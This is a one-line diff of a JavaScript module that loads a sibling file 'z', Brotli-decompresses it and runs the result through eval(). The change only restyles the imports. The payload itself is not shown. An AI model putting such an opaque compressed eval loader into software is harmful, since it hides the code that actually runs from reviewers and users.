@@ -1,1 +1,1 @@
-import z from'node:zlib';import f from'node:fs';eval(''+z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/z')))
+import{readFileSync as r}from'node:fs';import{brotliDecompressSync as b}from'node:zlib';eval(''+b(r(import.meta.dirname+'/z')))
